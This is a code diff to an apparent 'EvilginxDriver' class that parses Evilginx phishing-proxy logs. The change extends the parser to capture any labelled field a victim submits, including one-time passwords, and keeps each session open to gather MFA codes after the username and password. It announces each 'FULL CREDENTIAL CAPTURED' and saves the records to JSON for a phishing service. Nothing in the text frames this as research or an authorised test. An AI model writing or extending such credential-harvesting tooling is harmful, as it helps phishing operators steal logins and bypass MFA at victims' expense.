@@ -640,7 +640,7 @@ class EvilginxDriver:
                 self._save_credential(clean_line)
             
             # Multi-line Match
-            elif "[+++]" in clean_line and ("Username:" in clean_line or "Password:" in clean_line):
+            elif "[+++]" in clean_line and ":" in clean_line:
                 self._save_partial_credential(clean_line)
             
             elif "intercepted session token" in clean_line:
@@ -658,47 +658,48 @@ class EvilginxDriver:
         Handles split credential lines like:
         [+++] [0] Username: foo
         [+++] [0] Password: bar
+        [+++] [0] OTP: 123456
         """
         if not hasattr(self, "partial_creds"):
-             self.partial_creds = {} # {session_id: {user: None, pass: None, ts: ...}}
+             self.partial_creds = {} # {session_id: {fields: {}, ts: ...}}
 
         try:
-            # Extract Session ID: [0]
             sess_match = re.search(r"\[(\d+)\]", log_line)
             if not sess_match: return
             sess_id = sess_match.group(1)
             
             if sess_id not in self.partial_creds:
-                self.partial_creds[sess_id] = {"username": None, "password": None, "timestamp": datetime.now().isoformat()}
+                self.partial_creds[sess_id] = {"fields": {}, "timestamp": datetime.now().isoformat()}
 
-            # Extract Username
-            if "Username:" in log_line:
-                u = log_line.split("Username:")[1].strip()
-                self.partial_creds[sess_id]["username"] = u
+            # Extract generic Label: Value
+            # Format: [+++] [id] Label: Value
+            if ":" in log_line:
+                field_part = log_line.split("]", 2)[-1].strip()
+                if ":" in field_part:
+                    label, val = field_part.split(":", 1)
+                    label = label.strip()
+                    val = val.strip().strip("[]")
+                    self.partial_creds[sess_id]["fields"][label] = val
             
-            # Extract Password
-            if "Password:" in log_line:
-                p = log_line.split("Password:")[1].strip()
-                self.partial_creds[sess_id]["password"] = p
-            
-            # Check if complete
+            # Flush if we have Username AND Password (basic set) or if it's been idle (not implemented here)
+            # For now, we append to a flat fields list in the JSON
             creds = self.partial_creds[sess_id]
-            if creds["username"] and creds["password"]:
-                 print(f"[+] 💰 FULL CREDENTIAL CAPTURED (ID {sess_id}): {creds['username']}:{creds['password']}", flush=True)
-                 
-                 entry = {
-                    "timestamp": creds["timestamp"],
-                    "type": "credential",
-                    "username": creds["username"],
-                    "password": creds["password"],
-                    "source": "multi-line-capture" 
-                 }
-                 self._append_json(entry)
-                 # Clear entry to avoid dupes (or keep if updates needed? Better clear)
-                 del self.partial_creds[sess_id]
-
+            if "Username" in creds["fields"] and "Password" in creds["fields"]:
+                  print(f"[+] 💰 FULL CREDENTIAL CAPTURED (ID {sess_id}): {creds['fields']['Username']}", flush=True)
+                  
+                  entry = {
+                     "timestamp": creds["timestamp"],
+                     "type": "credential",
+                     "fields": creds["fields"],
+                     "username": creds["fields"].get("Username", ""),
+                     "password": creds["fields"].get("Password", ""),
+                     "source": "universal-capture" 
+                  }
+                  self._append_json(entry)
+                  # Don't clear immediately to allow gathering OTP/MFA after U/P
+                  # We'll rely on deduplication in PhishingService
         except Exception as e:
-            print(f"[-] Partial Cred Parse Error: {e}", flush=True)
+            print(f"[-] Universal Parse Error: {e}", flush=True)
 
     def _save_credential(self, log_line):
         import json
